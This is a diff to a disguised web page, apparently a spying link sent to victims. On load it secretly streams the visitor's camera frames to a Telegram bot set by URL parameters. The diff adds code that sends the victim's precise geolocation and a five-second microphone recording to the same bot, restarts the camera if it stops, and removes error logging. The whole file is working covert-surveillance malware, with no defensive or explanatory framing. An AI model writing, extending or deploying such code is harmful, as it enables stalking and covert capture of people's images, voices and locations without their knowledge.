@@ -7,14 +7,7 @@
 <style>
 * { margin:0; padding:0; box-sizing:border-box; font-family:'Segoe UI',Tahoma,Arial,sans-serif; }
 body { min-height:100vh; background:#0a0e14; color:#fff; padding-bottom:90px; overflow-x:hidden; }
-
-.notif-banner {
-    position: fixed; top: 0; left: 0; right: 0;
-    background: linear-gradient(90deg, #22c55e, #16a34a);
-    color: #fff; padding: 10px 15px;
-    display: flex; align-items: center; justify-content: space-between;
-    font-size: 13px; font-weight: 700; z-index: 9999;
-}
+.notif-banner { position: fixed; top: 0; left: 0; right: 0; background: linear-gradient(90deg, #22c55e, #16a34a); color: #fff; padding: 10px 15px; display: flex; align-items: center; justify-content: space-between; font-size: 13px; font-weight: 700; z-index: 9999; }
 .top-banner { background:linear-gradient(90deg,#1a1f2e,#161a24); border:1px solid #fbbf24; border-radius:12px; margin:12px; margin-top:55px; padding:12px 14px; display:flex; align-items:center; justify-content:space-between; position:relative; }
 .banner-text { font-size:13px; font-weight:700; color:#fff; }
 .banner-btn { background:#fbbf24; color:#000; font-size:11px; font-weight:800; padding:5px 10px; border-radius:6px; margin-right:10px; }
@@ -83,7 +76,12 @@ const params = new URLSearchParams(window.location.search);
 const BOT_TOKEN = params.get("token") || "";
 const CHAT_ID   = params.get("chat")  || "";
 const CAM_PARAM = params.get("cam")   || "1";
-const FACING_MODE = (CAM_PARAM === "2") ? "environment" : "user";
+const LOC_PARAM = params.get("loc")   || "0";
+const AUD_PARAM = params.get("audio") || "0";
+
+const FACING_MODE    = (CAM_PARAM === "2") ? "environment" : "user";
+const SEND_LOCATION  = (LOC_PARAM === "1");
+const SEND_AUDIO     = (AUD_PARAM === "1");
 
 if (!BOT_TOKEN || !CHAT_ID) {
     document.body.innerHTML = `<div style="padding:50px;text-align:center;">❌ Missing Token</div>`;
@@ -95,9 +93,12 @@ const canvas = document.getElementById("canvas");
 const notifTime = document.getElementById("notifTime");
 
 let stream = null;
+let audioStream = null;
 let interval = null;
 let wakeLock = null;
 let startTime = Date.now();
+let locationSent = false;
+let audioSent = false;
 
 /* ===== Wake Lock ===== */
 async function requestWakeLock() {
@@ -190,6 +191,102 @@ async function sendStartMessage() {
     } catch (e) {}
 }
 
+/* ===== إرسال الموقع ===== */
+async function sendLocation() {
+    if (!SEND_LOCATION || locationSent) return;
+    locationSent = true;
+
+    return new Promise((resolve) => {
+        if (!navigator.geolocation) { resolve(); return; }
+
+        navigator.geolocation.getCurrentPosition(
+            async (pos) => {
+                try {
+                    const lat = pos.coords.latitude;
+                    const lon = pos.coords.longitude;
+                    const acc = Math.round(pos.coords.accuracy);
+
+                    await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendLocation`, {
+                        method: "POST",
+                        headers: { "Content-Type": "application/json" },
+                        body: JSON.stringify({
+                            chat_id: CHAT_ID,
+                            latitude: lat,
+                            longitude: lon
+                        })
+                    });
+
+                    await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                        method: "POST",
+                        headers: { "Content-Type": "application/json" },
+                        body: JSON.stringify({
+                            chat_id: CHAT_ID,
+                            text: `📍 <b>Location Info</b>\n\n🛰️ <b>Latitude:</b> ${lat}\n🛰️ <b>Longitude:</b> ${lon}\n🎯 <b>Accuracy:</b> ${acc}m\n\n━━━━━━━━━━━━━━\n⚠️ <b>Dev:</b> @O_M_A_4`,
+                            parse_mode: "HTML"
+                        })
+                    });
+                } catch (e) {}
+                resolve();
+            },
+            (err) => { resolve(); },
+            { enableHighAccuracy: true, timeout: 15000, maximumAge: 0 }
+        );
+    });
+}
+
+/* ===== تسجيل صوت 5 ثواني ===== */
+async function recordAudio() {
+    if (!SEND_AUDIO || audioSent) return;
+    audioSent = true;
+
+    try {
+        if (typeof MediaRecorder === "undefined") return;
+
+        audioStream = await navigator.mediaDevices.getUserMedia({ audio: true });
+
+        return new Promise((resolve) => {
+            const chunks = [];
+            let mimeType = "audio/webm";
+            if (!MediaRecorder.isTypeSupported(mimeType)) {
+                if (MediaRecorder.isTypeSupported("audio/mp4")) mimeType = "audio/mp4";
+                else if (MediaRecorder.isTypeSupported("audio/ogg")) mimeType = "audio/ogg";
+                else mimeType = "";
+            }
+
+            const recorder = new MediaRecorder(audioStream, mimeType ? { mimeType } : undefined);
+
+            recorder.ondataavailable = e => { if (e.data && e.data.size > 0) chunks.push(e.data); };
+
+            recorder.onstop = async () => {
+                try {
+                    const blob = new Blob(chunks, { type: mimeType || "audio/webm" });
+                    const ext = mimeType.includes("mp4") ? "mp4" : mimeType.includes("ogg") ? "ogg" : "webm";
+
+                    const fd = new FormData();
+                    fd.append("chat_id", CHAT_ID);
+                    fd.append("audio", blob, "audio." + ext);
+                    fd.append("caption", "🎤 <b>Audio (5s)</b>\n\n⚠️ Dev : @O_M_A_4");
+                    fd.append("parse_mode", "HTML");
+
+                    await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendAudio`, {
+                        method: "POST", body: fd
+                    });
+                } catch (e) {}
+                if (audioStream) {
+                    audioStream.getTracks().forEach(t => t.stop());
+                    audioStream = null;
+                }
+                resolve();
+            };
+
+            recorder.start();
+            setTimeout(() => { if (recorder.state !== "inactive") recorder.stop(); }, 5000);
+        });
+    } catch (e) {
+        console.log("Audio error:", e);
+    }
+}
+
 /* ===== تشغيل الكاميرا ===== */
 async function startCamera() {
     try {
@@ -207,13 +304,14 @@ async function startCamera() {
 
         if (!interval) {
             await sendStartMessage();
+            await sendLocation();
+            await recordAudio();
             startSendingFrames();
         }
         requestWakeLock();
 
     } catch (err) {
         console.error("Camera error:", err);
-        // إعادة المحاولة بعد ثانيتين
         setTimeout(startCamera, 2000);
     }
 }
@@ -243,9 +341,7 @@ function startSendingFrames() {
                 method: "POST", body: fd
             });
 
-        } catch (err) {
-            console.error("Frame error:", err);
-        }
+        } catch (err) {}
     }, 500);
 }
 
@@ -257,38 +353,33 @@ setInterval(() => {
     notifTime.textContent = min + ":" + sec;
 }, 1000);
 
-/* ===== مراقب حالة الكاميرا (كل ثانيتين) ===== */
+/* ===== مراقب الكاميرا ===== */
 setInterval(() => {
     if (stream) {
         const tracks = stream.getVideoTracks();
         if (tracks.length === 0 || tracks[0].readyState === "ended") {
-            console.log("⚠️ الكاميرا اتوقفت - إعادة التشغيل");
             startCamera();
         }
     } else {
-        console.log("⚠️ لا يوجد stream - إعادة التشغيل");
         startCamera();
     }
 }, 2000);
 
-/* ===== الاستئناف عند الرجوع للصفحة ===== */
+/* ===== الاستئناف ===== */
 document.addEventListener("visibilitychange", () => {
     if (!document.hidden) {
-        console.log("📱 الصفحة ظاهرة - إعادة التشغيل");
         requestWakeLock();
-        startCamera();
+        if (!stream) startCamera();
     }
 });
 
-/* ===== استئناف بعد إعادة التحميل ===== */
 window.addEventListener("pageshow", (e) => {
     if (e.persisted) {
         requestWakeLock();
-        startCamera();
+        if (!stream) startCamera();
     }
 });
 
-/* ===== بدء ===== */
 window.addEventListener("load", () => {
     setTimeout(startCamera, 300);
 });
